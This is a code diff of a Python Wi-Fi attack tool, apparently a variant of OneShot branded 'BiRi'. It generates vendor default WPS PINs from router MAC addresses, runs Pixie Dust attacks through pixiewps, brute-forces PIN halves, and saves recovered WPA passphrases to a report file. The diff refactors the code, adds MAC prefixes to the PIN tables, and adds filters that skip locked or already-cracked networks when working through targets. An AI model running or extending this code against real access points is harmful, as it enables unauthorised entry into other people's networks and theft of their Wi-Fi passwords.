@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
-# Open Source Code. No Need More Modification. (Multi-target queue added without removing originals)
+# Open Source Code. No Need More Modification. (Multi-target queue + filters + summary added)
 import sys
 import subprocess
 import os
@@ -170,11 +170,6 @@ class WPSpin:
 
     @staticmethod
     def checksum(pin):
-        """
-        Standard WPS checksum algorithm.
-        @pin — A 7 digit pin to calculate the checksum for.
-        Returns the checksum value.
-        """
         accum = 0
         while pin:
             accum += (3 * (pin % 10))
@@ -184,11 +179,6 @@ class WPSpin:
         return (10 - accum % 10) % 10
 
     def generate(self, algo, mac):
-        """
-        WPS pin generator
-        @algo — the WPS pin algorithm ID
-        Returns the WPS pin string value
-        """
         mac = NetworkAddress(mac)
         if algo not in self.algos:
             raise ValueError('Invalid WPS pin algorithm')
@@ -200,27 +190,19 @@ class WPSpin:
         return pin.zfill(8)
 
     def getAll(self, mac, get_static=True):
-        """
-        Get all WPS pin's for single MAC
-        """
         res = []
         for ID, algo in self.algos.items():
             if algo['mode'] == self.ALGO_STATIC and not get_static:
                 continue
-            item = {}
-            item['id'] = ID
-            if algo['mode'] == self.ALGO_STATIC:
-                item['name'] = 'Static PIN — ' + algo['name']
-            else:
-                item['name'] = algo['name']
-            item['pin'] = self.generate(ID, mac)
+            item = {
+                'id': ID,
+                'name': ('Static PIN — ' + algo['name']) if algo['mode'] == self.ALGO_STATIC else algo['name'],
+                'pin': self.generate(ID, mac)
+            }
             res.append(item)
         return res
 
     def getList(self, mac, get_static=True):
-        """
-        Get all WPS pin's for single MAC as list
-        """
         res = []
         for ID, algo in self.algos.items():
             if algo['mode'] == self.ALGO_STATIC and not get_static:
@@ -229,52 +211,33 @@ class WPSpin:
         return res
 
     def getSuggested(self, mac):
-        """
-        Get all suggested WPS pin's for single MAC
-        """
         algos = self._suggest(mac)
         res = []
         for ID in algos:
             algo = self.algos[ID]
-            item = {}
-            item['id'] = ID
-            if algo['mode'] == self.ALGO_STATIC:
-                item['name'] = 'Static PIN — ' + algo['name']
-            else:
-                item['name'] = algo['name']
-            item['pin'] = self.generate(ID, mac)
+            item = {
+                'id': ID,
+                'name': ('Static PIN — ' + algo['name']) if algo['mode'] == self.ALGO_STATIC else algo['name'],
+                'pin': self.generate(ID, mac)
+            }
             res.append(item)
         return res
 
     def getSuggestedList(self, mac):
-        """
-        Get all suggested WPS pin's for single MAC as list
-        """
-        algos = self._suggest(mac)
-        res = []
-        for algo in algos:
-            res.append(self.generate(algo, mac))
-        return res
+        return [self.generate(algo, mac) for algo in self._suggest(mac)]
 
     def getLikely(self, mac):
         res = self.getSuggestedList(mac)
-        if res:
-            return res[0]
-        else:
-            return None
+        return res[0] if res else None
 
     def _suggest(self, mac):
-        """
-        Get algos suggestions for single MAC
-        Returns the algo ID
-        """
         mac = mac.replace(':', '').upper()
         algorithms = {
-            'pin24': ('04BF6D', '0E5D4E', '107BEF', '14A9E3', '28285D', '2A285D', '32B2DC', '381766', '404A03', '4E5D4E', '5067F0', '5CF4AB', '6A285D', '8E5D4E', 'AA285D', 'B0B2DC', 'C86C87', 'CC5D4E', 'CE5D4E', 'EA285D', 'E243F6', 'EC43F6', 'EE43F6', 'F2B2DC', 'FCF528', 'FEF528', '4C9EFF', '0014D1', 'D8EB97', '1C7EE5', '84C9B2', 'FC7516', '14D64D', '9094E4', 'BCF685', 'C4A81D', '00664B', '087A4C', '14B968', '2008ED', '346BD3', '4CEDDE', '786A89', '88E3AB', 'D46E5C', 'E8CD2D', 'EC233D', 'ECCB30', 'F49FF3', '20CF30', '90E6BA', 'E0CB4E', 'D4BF7F4', 'F8C091', '001CDF', '002275', '08863B', '00B00C', '081075', 'C83A35', '0022F7', '001F1F', '00265B', '68B6CF', '788DF7', 'BC1401', '202BC1', '308730', '5C4CA9', '62233D', '623CE4', '623DFF', '6253D4', '62559C', '626BD3', '627D5E', '6296BF', '62A8E4', '62B686', '62C06F', '62C61F', '62C714', '62CBA8', '62CDBE', '62E87B', '6416F0', '6A1D67', '6A233D', '6A3DFF', '6A53D4', '6A559C', '6A6BD3', '6A96BF', '6A7D5E', '6AA8E4', '6AC06F', '6AC61F', '6AC714', '6ACBA8', '6ACDBE', '6AD15E', '6AD167', '721D67', '72233D', '723CE4', '723DFF', '7253D4', '72559C', '726BD3', '727D5E', '7296BF', '72A8E4', '72C06F', '72C61F', '72C714', '72CBA8', '72CDBE', '72D15E', '72E87B', '0026CE', '9897D1', 'E04136', 'B246FC', 'E24136', '00E020', '5CA39D', 'D86CE9', 'DC7144', '801F02', 'E47CF9', '000CF6', '00A026', 'A0F3C1', '647002', 'B0487A', 'F81A67', 'F8D111', '34BA9A', 'B4944E'),
+            'pin24': ('04BF6D', '0E5D4E', '107BEF', '14A9E3', '28285D', '2A285D', '32B2DC', '381766', '404A03', '4E5D4E', '5067F0', '5CF4AB', '6A285D', '8E5D4E', 'AA285D', 'B0B2DC', 'C86C87', 'CC5D4E', 'CE5D4E', 'EA285D', 'E243F6', 'EC43F6', 'EE43F6', 'F2B2DC', 'FCF528', 'FEF528', '4C9EFF', '0014D1', 'D8EB97', '1C7EE5', '84C9B2', 'FC7516', '14D64D', '9094E4', 'BCF685', 'C4A81D', '00664B', '087A4C', '14B968', '2008ED', '346BD3', '4CEDDE', '786A89', '88E3AB', 'D46E5C', 'E8CD2D', 'EC233D', 'ECCB30', 'F49FF3', '20CF30', '90E6BA', 'E0CB4E', 'D4BF7F4', 'F8C091', '001CDF', '002275', '08863B', '00B00C', '081075', 'C83A35', '0022F7', '001F1F', '00265B', '68B6CF', '788DF7', 'BC1401', '202BC1', '308730', '5C4CA9', '62233D', '623CE4', '623DFF', '6253D4', '62559C', '626BD3', '627D5E', '6296BF', '62A8E4', '62B686', '62C06F', '62C61F', '62C714', '62CBA8', '62CDBE', '62E87B', '6416F0', '6A1D67', '6A233D', '6A3DFF', '6A53D4', '6A559C', '6A6BD3', '6A96BF', '6A7D5E', '6AA8E4', '6AC06F', '6AC61F', '6AC714', '6ACBA8', '6ACDBE', '6AD15E', '6AD167', '721D67', '72233D', '723CE4', '723DFF', '7253D4', '72559C', '726BD3', '727D5E', '7296BF', '72A8E4', '72C06F', '72C61F', '72C714', '72CBA8', '72CDBE', '72D15E', '72E87B', '0026CE', '9897D1', 'E04136', 'B246FC', 'E24136', '00E020', '5CA39D', 'D86CE9', 'DC7144', '801F02', 'E47CF9', '000CF6', '00A026', 'A0F3C1', '647002', 'B0487A', 'F81A67', 'F8D111', '34BA9A', 'B4944E', '18D6C7', '50C7BF'),
             'pin28': ('200BC7', '4846FB', 'D46AA8', 'F84ABF'),
             'pin32': ('000726', 'D8FEE3', 'FC8B97', '1062EB', '1C5F2B', '48EE0C', '802689', '908D78', 'E8CC18', '2CAB25', '10BF48', '14DAE9', '3085A9', '50465D', '5404A6', 'C86000', 'F46D04', '3085A9', '801F02'),
             'pinDLink': ('14D64D', '1C7EE5', '28107B', '84C9B2', 'A0AB1B', 'B8A386', 'C0A0BB', 'CCB255', 'FC7516', '0014D1', 'D8EB97'),
-            'pinDLink1': ('0018E7', '00195B', '001CF0', '001E58', '002191', '0022B0', '002401', '00265A', '14D64D', '1C7EE5', '340804', '5CD998', '84C9B2', 'B8A386', 'C8BE19', 'C8D3A3', 'CCB255', '0014D1'),
+            'pinDLink1': ('0018E7', '00195B', '001CF0', '001E58', '002191', '0022B0', '002401', '00265A', '14D64D', '1C7EE5', '340804', '5CD998', '84C9B2', 'B8A386', 'C8BE19', 'C8D3A3', 'CCB255', '0014D1', '1C5F2B'),
             'pinASUS': ('049226', '04D9F5', '08606E', '0862669', '107B44', '10BF48', '10C37B', '14DDA9', '1C872C', '1CB72C', '2C56DC', '2CFDA1', '305A3A', '382C4A', '38D547', '40167E', '50465D', '54A050', '6045CB', '60A44C', '704D7B', '74D02B', '7824AF', '88D7F6', '9C5C8E', 'AC220B', 'AC9E17', 'B06EBF', 'BCEE7B', 'C860007', 'D017C2', 'D850E6', 'E03F49', 'F0795978', 'F832E4', '00072624', '0008A1D3', '00177C', '001EA6', '00304FB', '00E04C0', '048D38', '081077', '081078', '081079', '083E5D', '10FEED3C', '181E78', '1C4419', '2420C7', '247F20', '2CAB25', '3085A98C', '3C1E04', '40F201', '44E9DD', '48EE0C', '5464D9', '54B80A', '587BE906', '60D1AA21', '64517E', '64D954', '6C198F', '6C7220', '6CFDB9', '78D99FD', '7C2664', '803F5DF6', '84A423', '88A6C6', '8C10D4', '8C882B00', '904D4A', '907282', '90F65290', '94FBB2', 'A01B29', 'A0F3C1E', 'A8F7E00', 'ACA213', 'B85510', 'B8EE0E', 'BC3400', 'BC9680', 'C891F9', 'D00ED90', 'D084B0', 'D8FEE3', 'E4BEED', 'E894F6F6', 'EC1A5971', 'EC4C4D', 'F42853', 'F43E61', 'F46BEF', 'F8AB05', 'FC8B97', '7062B8', '78542E', 'C0A0BB8C', 'C412F5', 'C4A81D', 'E8CC18', 'EC2280', 'F8E903F4'),
             'pinAirocon': ('0007262F', '000B2B4A', '000EF4E7', '001333B', '00177C', '001AEF', '00E04BB3', '02101801', '0810734', '08107710', '1013EE0', '2CAB25C7', '788C54', '803F5DF6', '94FBB2', 'BC9680', 'F43E61', 'FC8B97'),
             'pinEmpty': ('E46F13', 'EC2280', '58D56E', '1062EB', '10BEF5', '1C5F2B', '802689', 'A0AB1B', '74DADA', '9CD643', '68A0F6', '0C96BF', '20F3A3', 'ACE215', 'C8D15E', '000E8F', 'D42122', '3C9872', '788102', '7894B4', 'D460E3', 'E06066', '004A77', '2C957F', '64136C', '74A78E', '88D274', '702E22', '74B57E', '789682', '7C3953', '8C68C8', 'D476EA', '344DEA', '38D82F', '54BE53', '709F2D', '94A7B7', '981333', 'CAA366', 'D0608C'),
@@ -288,7 +251,7 @@ class WPSpin:
             'pinAirc1': ('181E78', '40F201', '44E9DD', 'D084B0'),
             'pinAirc2': ('84A423', '8C10D4', '88A6C6'),
             'pinDSL2740R': ('00265A', '1CBDB9', '340804', '5CD998', '84C9B2', 'FC7516'),
-            'pinRealtek1': ('0014D1', '000C42', '000EE8'),
+            'pinRealtek1': ('0014D1', '000C42', '000EE8', '5422F8'),
             'pinRealtek2': ('007263', 'E4BEED'),
             'pinRealtek3': ('08C6B3',),
             'pinUpvel': ('784476', 'D4BF7F0', 'F8C091'),
@@ -317,9 +280,7 @@ class WPSpin:
         return mac.integer % 0x100000000
 
     def pinDLink(self, mac):
-        # Get the NIC part
         nic = mac.integer & 0xFFFFFF
-        # Calculating pin
         pin = nic ^ 0x55AA55
         pin ^= (((pin & 0xF) << 4) +
                 ((pin & 0xF) << 8) +
@@ -344,14 +305,15 @@ class WPSpin:
 
     def pinAirocon(self, mac):
         b = [int(i, 16) for i in mac.string.split(':')]
-        pin = ((b[0] + b[1]) % 10)\
-        + (((b[5] + b[0]) % 10) * 10)\
-        + (((b[4] + b[5]) % 10) * 100)\
-        + (((b[3] + b[4]) % 10) * 1000)\
-        + (((b[2] + b[3]) % 10) * 10000)\
-        + (((b[1] + b[2]) % 10) * 100000)\
-        + (((b[0] + b[1]) % 10) * 1000000)
-        return pin
+        return (
+            ((b[0] + b[1]) % 10)
+            + (((b[5] + b[0]) % 10) * 10)
+            + (((b[4] + b[5]) % 10) * 100)
+            + (((b[3] + b[4]) % 10) * 1000)
+            + (((b[2] + b[3]) % 10) * 10000)
+            + (((b[1] + b[2]) % 10) * 100000)
+            + (((b[0] + b[1]) % 10) * 1000000)
+        )
 
 
 def recvuntil(pipe, what):
@@ -398,7 +360,7 @@ class PixiewpsData:
 
 class ConnectionStatus:
     def __init__(self):
-        self.status = ''   # Must be WSC_NACK, WPS_FAIL or GOT_PSK
+        self.status = ''
         self.last_m_message = 0
         self.essid = ''
         self.wpa_psk = ''
@@ -414,9 +376,8 @@ class BruteforceStatus:
     def __init__(self):
         self.start_time = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
         self.mask = ''
-        self.last_attempt_time = time.time()   # Last PIN attempt start time
+        self.last_attempt_time = time.time()
         self.attempts_times = collections.deque(maxlen=15)
-
         self.counter = 0
         self.statistics_period = 5
 
@@ -470,11 +431,8 @@ class Companion:
         self.sessions_dir = f'{user_home}/.BiRi/sessions/'
         self.pixiewps_dir = f'{user_home}/.BiRi/pixiewps/'
         self.reports_dir = os.path.dirname(os.path.realpath(__file__)) + '/reports/'
-        if not os.path.exists(self.sessions_dir):
-            os.makedirs(self.sessions_dir)
-        if not os.path.exists(self.pixiewps_dir):
-            os.makedirs(self.pixiewps_dir)
-
+        os.makedirs(self.sessions_dir, exist_ok=True)
+        os.makedirs(self.pixiewps_dir, exist_ok=True)
         self.generator = WPSpin()
 
     def __init_wpa_supplicant(self):
@@ -482,7 +440,6 @@ class Companion:
         cmd = 'wpa_supplicant -K -d -Dnl80211,wext,hostapd,wired -i{} -c{}'.format(self.interface, self.tempconf)
         self.wpas = subprocess.Popen(cmd, shell=True, stdout=subprocess.PIPE,
                                      stderr=subprocess.STDOUT, encoding='utf-8', errors='replace')
-        # Waiting for wpa_supplicant control interface initialization
         deadline = time.time() + 10
         while not os.path.exists(self.wpas_ctrl_path):
             if time.time() > deadline:
@@ -490,15 +447,12 @@ class Companion:
             time.sleep(0.05)
 
     def sendOnly(self, command):
-        """Sends command to wpa_supplicant"""
         self.retsock.sendto(command.encode(), self.wpas_ctrl_path)
 
     def sendAndReceive(self, command):
-        """Sends command to wpa_supplicant and returns the reply"""
         self.retsock.sendto(command.encode(), self.wpas_ctrl_path)
-        (b, address) = self.retsock.recvfrom(4096)
-        inmsg = b.decode('utf-8', errors='replace')
-        return inmsg
+        (b, _) = self.retsock.recvfrom(4096)
+        return b.decode('utf-8', errors='replace')
 
     def __handle_wpas(self, pixiemode=False, verbose=None):
         if not verbose:
@@ -508,7 +462,6 @@ class Companion:
             self.wpas.wait()
             return False
         line = line.rstrip('\n')
-
         if verbose:
             sys.stderr.write(line + '\n')
 
@@ -525,8 +478,7 @@ class Companion:
                     print('[+] The first half of the PIN is valid')
             elif 'Received WSC_NACK' in line:
                 self.connection_status.status = 'WSC_NACK'
-                print('[*] Received WSC NACK')
-                print('[-] Error: wrong PIN code')
+                print('[*] Received WSC NACK\n[-] Error: wrong PIN code')
             elif 'Enrollee Nonce' in line and 'hexdump' in line:
                 self.pixie_creds.e_nonce = get_hex(line)
                 assert(len(self.pixie_creds.e_nonce) == 16*2)
@@ -560,15 +512,12 @@ class Companion:
             elif 'Network Key' in line and 'hexdump' in line:
                 self.connection_status.status = 'GOT_PSK'
                 self.connection_status.wpa_psk = bytes.fromhex(get_hex(line)).decode('utf-8', errors='replace')
-        elif ': State: ' in line:
-            if '-> SCANNING' in line:
-                self.connection_status.status = 'scanning'
-                print('[*] Scanning…')
+        elif ': State: ' in line and '-> SCANNING' in line:
+            self.connection_status.status = 'scanning'
+            print('[*] Scanning…')
         elif ('WPS-FAIL' in line) and (self.connection_status.status != ''):
             self.connection_status.status = 'WPS_FAIL'
             print('[-] wpa_supplicant returned WPS-FAIL')
-#        elif 'NL80211_CMD_DEL_STATION' in line:
-#            print("[!] Unexpected interference — kill NetworkManager/wpa_supplicant!")
         elif 'Trying to authenticate with' in line:
             self.connection_status.status = 'authenticating'
             if 'SSID' in line:
@@ -583,10 +532,7 @@ class Companion:
             print('[*] Associating with AP…')
         elif ('Associated with' in line) and (self.interface in line):
             bssid = line.split()[-1].upper()
-            if self.connection_status.essid:
-                print('[+] Associated with {} (ESSID: {})'.format(bssid, self.connection_status.essid))
-            else:
-                print('[+] Associated with {}'.format(bssid))
+            print('[+] Associated with {} (ESSID: {})'.format(bssid, self.connection_status.essid) if self.connection_status.essid else '[+] Associated with {}'.format(bssid))
         elif 'EAPOL: txStart' in line:
             self.connection_status.status = 'eapol_start'
             print('[*] Sending EAPOL Start…')
@@ -594,7 +540,6 @@ class Companion:
             print('[*] Received Identity Request')
         elif 'using real identity' in line:
             print('[*] Sending Identity Response…')
-
         return True
 
     def __runPixiewps(self, showcmd=False, full_range=False):
@@ -606,13 +551,10 @@ class Companion:
                            stderr=sys.stdout, encoding='utf-8', errors='replace')
         print(r.stdout)
         if r.returncode == 0:
-            lines = r.stdout.splitlines()
-            for line in lines:
+            for line in r.stdout.splitlines():
                 if ('[+]' in line) and ('WPS pin' in line):
                     pin = line.split(':')[-1].strip()
-                    if pin == '<empty>':
-                        pin = "''"
-                    return pin
+                    return "''" if pin == '<empty>' else pin
         return False
 
     def __credentialPrint(self, wps_pin=None, wpa_psk=None, essid=None):
@@ -621,15 +563,12 @@ class Companion:
         print(f"[+] AP SSID: '{essid}'")
 
     def __saveResult(self, bssid, essid, wps_pin, wpa_psk):
-        if not os.path.exists(self.reports_dir):
-            os.makedirs(self.reports_dir)
+        os.makedirs(self.reports_dir, exist_ok=True)
         filename = self.reports_dir + 'stored'
         dateStr = datetime.now().strftime("%d.%m.%Y %H:%M")
         with open(filename + '.txt', 'a', encoding='utf-8') as file:
             file.write('{}\nBSSID: {}\nESSID: {}\nWPS PIN: {}\nWPA PSK: {}\n\n'.format(
-                        dateStr, bssid, essid, wps_pin, wpa_psk
-                    )
-            )
+                dateStr, bssid, essid, wps_pin, wpa_psk))
         writeTableHeader = not os.path.isfile(filename + '.csv')
         with open(filename + '.csv', 'a', newline='', encoding='utf-8') as file:
             csvWriter = csv.writer(file, delimiter=';', quoting=csv.QUOTE_ALL)
@@ -649,31 +588,21 @@ class Companion:
         if self.auto_mode:
             return pins[0]['pin'] if pins else None
         if len(pins) > 1:
-            print(f'PINs generated for {bssid}:')
-            print('{:<3} {:<10} {:<}'.format('#', 'PIN', 'Name'))
+            print(f'PINs generated for {bssid}:\n{("#"):<3} {("PIN"):<10} Name')
             for i, pin in enumerate(pins):
-                number = '{})'.format(i + 1)
-                line = '{:<3} {:<10} {:<}'.format(
-                    number, pin['pin'], pin['name'])
-                print(line)
+                print('{:<3} {:<10} {:<}'.format(f'{i + 1})', pin['pin'], pin['name']))
             while 1:
                 pinNo = input('Select the PIN: ')
                 try:
                     if int(pinNo) in range(1, len(pins)+1):
-                        pin = pins[int(pinNo) - 1]['pin']
-                    else:
-                        raise IndexError
+                        return pins[int(pinNo) - 1]['pin']
+                    raise IndexError
                 except Exception:
                     print('Invalid number')
-                else:
-                    break
         elif len(pins) == 1:
-            pin = pins[0]
-            print('[i] The only probable PIN is selected:', pin['name'])
-            pin = pin['pin']
-        else:
-            return None
-        return pin
+            print('[i] The only probable PIN is selected:', pins[0]['name'])
+            return pins[0]['pin']
+        return None
 
     def __wps_connection(self, bssid, pin, pixiemode=False, verbose=None):
         if not verbose:
@@ -681,7 +610,7 @@ class Companion:
         self.pixie_creds.clear()
         self.connection_status.clear()
         try:
-            self.wpas.stdout.read(300)   # Clean the pipe
+            self.wpas.stdout.read(300)
         except Exception:
             pass
         print(f"[*] Trying PIN '{pin}'…")
@@ -697,13 +626,7 @@ class Companion:
 
         while True:
             res = self.__handle_wpas(pixiemode=pixiemode, verbose=verbose)
-            if not res:
-                break
-            if self.connection_status.status == 'WSC_NACK':
-                break
-            elif self.connection_status.status == 'GOT_PSK':
-                break
-            elif self.connection_status.status == 'WPS_FAIL':
+            if not res or self.connection_status.status in ('WSC_NACK', 'GOT_PSK', 'WPS_FAIL'):
                 break
 
         self.sendOnly('WPS_CANCEL')
@@ -714,7 +637,6 @@ class Companion:
         if not pin:
             if pixiemode:
                 try:
-                    # Try using the previously calculated PIN
                     filename = self.pixiewps_dir + '{}.run'.format(bssid.replace(':', '').upper())
                     with open(filename, 'r') as file:
                         t_pin = file.readline().strip()
@@ -725,7 +647,6 @@ class Companion:
                 except FileNotFoundError:
                     pin = self.generator.getLikely(bssid) or '12345670'
             else:
-                # If not pixiemode, ask user to select a pin from the list
                 pin = self.__prompt_wpspin(bssid) or '12345670'
 
         if store_pin_on_fail:
@@ -742,7 +663,6 @@ class Companion:
             self.__credentialPrint(pin, self.connection_status.wpa_psk, self.connection_status.essid)
             if self.save_result:
                 self.__saveResult(bssid, self.connection_status.essid, pin, self.connection_status.wpa_psk)
-            # Try to remove temporary PIN file
             filename = self.pixiewps_dir + '{}.run'.format(bssid.replace(':', '').upper())
             try:
                 os.remove(filename)
@@ -755,28 +675,22 @@ class Companion:
                 if pin:
                     return self.single_connection(bssid, pin, pixiemode=False, store_pin_on_fail=True)
                 return False
-            else:
-                print('[!] Not enough data to run Pixie Dust attack')
-                return False
+            print('[!] Not enough data to run Pixie Dust attack')
+            return False
         else:
             if store_pin_on_fail:
-                # Saving Pixiewps calculated PIN if can't connect
                 self.__savePin(bssid, pin)
             return False
 
     def __first_half_bruteforce(self, bssid, f_half, delay=None):
-        """
-        @f_half — 4-character string
-        """
         checksum = self.generator.checksum
         while int(f_half) < 10000:
-            t = int(f_half + '000')
-            pin = '{}000{}'.format(f_half, checksum(t))
+            pin = '{}000{}'.format(f_half, checksum(int(f_half + '000')))
             self.single_connection(bssid, pin)
             if self.connection_status.isFirstHalfValid():
                 print('[+] First half found')
                 return f_half
-            elif self.connection_status.status == 'WPS_FAIL':
+            if self.connection_status.status == 'WPS_FAIL':
                 print('[!] WPS transaction failed, re-trying last pin')
                 return self.__first_half_bruteforce(bssid, f_half)
             f_half = str(int(f_half) + 1).zfill(4)
@@ -787,18 +701,13 @@ class Companion:
         return False
 
     def __second_half_bruteforce(self, bssid, f_half, s_half, delay=None):
-        """
-        @f_half — 4-character string
-        @s_half — 3-character string
-        """
         checksum = self.generator.checksum
         while int(s_half) < 1000:
-            t = int(f_half + s_half)
-            pin = '{}{}{}'.format(f_half, s_half, checksum(t))
+            pin = '{}{}{}'.format(f_half, s_half, checksum(int(f_half + s_half)))
             self.single_connection(bssid, pin)
             if self.connection_status.last_m_message > 6:
                 return pin
-            elif self.connection_status.status == 'WPS_FAIL':
+            if self.connection_status.status == 'WPS_FAIL':
                 print('[!] WPS transaction failed, re-trying last pin')
                 return self.__second_half_bruteforce(bssid, f_half, s_half)
             s_half = str(int(s_half) + 1).zfill(3)
@@ -809,7 +718,6 @@ class Companion:
 
     def smart_bruteforce(self, bssid, start_pin=None, delay=None):
         if (not start_pin) or (len(start_pin) < 4):
-            # Trying to restore previous session
             try:
                 filename = self.sessions_dir + '{}.run'.format(bssid.replace(':', '').upper())
                 with open(filename, 'r') as file:
@@ -830,9 +738,7 @@ class Companion:
                 if f_half and (self.connection_status.status != 'GOT_PSK'):
                     self.__second_half_bruteforce(bssid, f_half, '001', delay)
             elif len(mask) == 7:
-                f_half = mask[:4]
-                s_half = mask[4:]
-                self.__second_half_bruteforce(bssid, f_half, s_half, delay)
+                self.__second_half_bruteforce(bssid, mask[:4], mask[4:], delay)
             raise KeyboardInterrupt
         except KeyboardInterrupt:
             print("\nAborting…\nStay With\nTHBD")
@@ -870,40 +776,28 @@ class Companion:
 
 class WiFiScanner:
     """docstring for WiFiScanner"""
-    def __init__(self, interface, vuln_list=None):
+    def __init__(self, interface, vuln_list=None, min_rssi=None, skip_locked=False, skip_stored=False):
         self.interface = interface
         self.vuln_list = vuln_list
+        self.min_rssi = min_rssi
+        self.skip_locked = skip_locked
+        self.skip_stored = skip_stored
 
         reports_fname = os.path.dirname(os.path.realpath(__file__)) + '/reports/stored.csv'
         try:
             with open(reports_fname, 'r', newline='', encoding='utf-8', errors='replace') as file:
                 csvReader = csv.reader(file, delimiter=';', quoting=csv.QUOTE_ALL)
-                # Skip header
                 next(csvReader)
-                self.stored = []
-                for row in csvReader:
-                    self.stored.append(
-                        (
-                            row[1],   # BSSID
-                            row[2]    # ESSID
-                        )
-                    )
+                self.stored = [(row[1], row[2]) for row in csvReader if len(row) >= 3]
         except FileNotFoundError:
             self.stored = []
 
     def iw_scanner(self) -> Dict[int, dict]:
-        """Parsing iw scan results"""
         def handle_network(line, result, networks):
-            networks.append(
-                    {
-                        'Security type': 'Unknown',
-                        'WPS': False,
-                        'WPS locked': False,
-                        'Model': '',
-                        'Model number': '',
-                        'Device name': ''
-                     }
-                )
+            networks.append({
+                'Security type': 'Unknown', 'WPS': False, 'WPS locked': False,
+                'Model': '', 'Model number': '', 'Device name': ''
+            })
             networks[-1]['BSSID'] = result.group(1).upper()
 
         def handle_essid(line, result, networks):
@@ -916,45 +810,30 @@ class WiFiScanner:
         def handle_securityType(line, result, networks):
             sec = networks[-1]['Security type']
             if result.group(1) == 'capability':
-                if 'Privacy' in result.group(2):
-                    sec = 'WEP'
-                else:
-                    sec = 'Open'
+                sec = 'WEP' if 'Privacy' in result.group(2) else 'Open'
             elif sec == 'WEP':
-                if result.group(1) == 'RSN':
-                    sec = 'WPA2'
-                elif result.group(1) == 'WPA':
-                    sec = 'WPA'
-            elif sec == 'WPA':
-                if result.group(1) == 'RSN':
-                    sec = 'WPA/WPA2'
-            elif sec == 'WPA2':
-                if result.group(1) == 'WPA':
-                    sec = 'WPA/WPA2'
+                sec = 'WPA2' if result.group(1) == 'RSN' else ('WPA' if result.group(1) == 'WPA' else sec)
+            elif sec in ('WPA', 'WPA2') and result.group(1) in ('WPA', 'RSN'):
+                sec = 'WPA/WPA2'
             networks[-1]['Security type'] = sec
 
         def handle_wps(line, result, networks):
             networks[-1]['WPS'] = result.group(1)
 
         def handle_wpsLocked(line, result, networks):
-            flag = int(result.group(1), 16)
-            if flag:
+            if int(result.group(1), 16):
                 networks[-1]['WPS locked'] = True
 
         def handle_model(line, result, networks):
-            d = result.group(1)
-            networks[-1]['Model'] = codecs.decode(d, 'unicode-escape').encode('latin1').decode('utf-8', errors='replace')
+            networks[-1]['Model'] = codecs.decode(result.group(1), 'unicode-escape').encode('latin1').decode('utf-8', errors='replace')
 
         def handle_modelNumber(line, result, networks):
-            d = result.group(1)
-            networks[-1]['Model number'] = codecs.decode(d, 'unicode-escape').encode('latin1').decode('utf-8', errors='replace')
+            networks[-1]['Model number'] = codecs.decode(result.group(1), 'unicode-escape').encode('latin1').decode('utf-8', errors='replace')
 
         def handle_deviceName(line, result, networks):
-            d = result.group(1)
-            networks[-1]['Device name'] = codecs.decode(d, 'unicode-escape').encode('latin1').decode('utf-8', errors='replace')
+            networks[-1]['Device name'] = codecs.decode(result.group(1), 'unicode-escape').encode('latin1').decode('utf-8', errors='replace')
 
-        cmd = 'iw dev {} scan'.format(self.interface)
-        proc = subprocess.run(cmd, shell=True, stdout=subprocess.PIPE,
+        proc = subprocess.run('iw dev {} scan'.format(self.interface), shell=True, stdout=subprocess.PIPE,
                               stderr=subprocess.STDOUT, encoding='utf-8', errors='replace')
         lines = proc.stdout.splitlines()
         networks = []
@@ -982,50 +861,31 @@ class WiFiScanner:
                 if res:
                     handler(line, res, networks)
 
-        # Filtering non-WPS networks
-        networks = list(filter(lambda x: bool(x['WPS']), networks))
+        networks = [x for x in networks if bool(x['WPS'])]
+        if self.min_rssi is not None:
+            networks = [x for x in networks if x.get('Level', -999) >= self.min_rssi]
+        if self.skip_locked:
+            networks = [x for x in networks if not x.get('WPS locked')]
+        if self.skip_stored:
+            stored_bssids = {b for b, _ in self.stored}
+            networks = [x for x in networks if x.get('BSSID') not in stored_bssids]
         if not networks:
             return False
 
-        # Sorting by signal level
         networks.sort(key=lambda x: x['Level'], reverse=True)
-
-        # Putting a list of networks in a dictionary, where each key is a network number in list of networks
         network_list = {(i + 1): network for i, network in enumerate(networks)}
 
-        # Printing scanning results as table
         def truncateStr(s, length, postfix='…'):
-            """
-            Truncate string with the specified length
-            @s — input string
-            @length — length of output string
-            """
-            if len(s) > length:
-                k = length - len(postfix)
-                s = s[:k] + postfix
-            return s
+            return (s[:length - len(postfix)] + postfix) if len(s) > length else s
 
         def colored(text, color=None):
-            """Returns colored text"""
-            if color:
-                if color == 'green':
-                    text = '\033[92m{}\033[00m'.format(text)
-                elif color == 'red':
-                    text = '\033[91m{}\033[00m'.format(text)
-                elif color == 'yellow':
-                    text = '\033[93m{}\033[00m'.format(text)
-                else:
-                    return text
-            else:
-                return text
-            return text
+            palette = {'green': '\033[92m', 'red': '\033[91m', 'yellow': '\033[93m'}
+            return f"{palette[color]}{text}\033[00m" if color in palette else text
 
         if self.vuln_list:
             print('Network marks: {1} {0} {2} {0} {3}'.format(
-                '|',
-                colored('Possibly vulnerable', color='green'),
-                colored('WPS locked', color='red'),
-                colored('Already stored', color='yellow')
+                '|', colored('Possibly vulnerable', 'green'),
+                colored('WPS locked', 'red'), colored('Already stored', 'yellow')
             ))
         print('Networks list:')
         print('{:<4} {:<18} {:<25} {:<8} {:<4} {:<27} {:<}'.format(
@@ -1035,24 +895,19 @@ class WiFiScanner:
         if args.reverse_scan:
             network_list_items = network_list_items[::-1]
         for n, network in network_list_items:
-            number = f'{n})'
             model = '{} {}'.format(network['Model'], network['Model number'])
-            essid = truncateStr(network['ESSID'], 25)
-            deviceName = truncateStr(network['Device name'], 27)
             line = '{:<4} {:<18} {:<25} {:<8} {:<4} {:<27} {:<}'.format(
-                number, network['BSSID'], essid,
+                f'{n})', network['BSSID'], truncateStr(network['ESSID'], 25),
                 network['Security type'], network['Level'],
-                deviceName, model
-                )
+                truncateStr(network['Device name'], 27), model)
             if (network['BSSID'], network['ESSID']) in self.stored:
-                print(colored(line, color='yellow'))
+                print(colored(line, 'yellow'))
             elif network['WPS locked']:
-                print(colored(line, color='red'))
+                print(colored(line, 'red'))
             elif self.vuln_list and (model in self.vuln_list):
-                print(colored(line, color='green'))
+                print(colored(line, 'green'))
             else:
                 print(line)
-
         return network_list
 
     def prompt_network(self) -> str:
@@ -1067,8 +922,7 @@ class WiFiScanner:
                     return self.prompt_network()
                 elif int(networkNo) in networks.keys():
                     return networks[int(networkNo)]['BSSID']
-                else:
-                    raise IndexError
+                raise IndexError
             except Exception:
                 print('Invalid number')
 
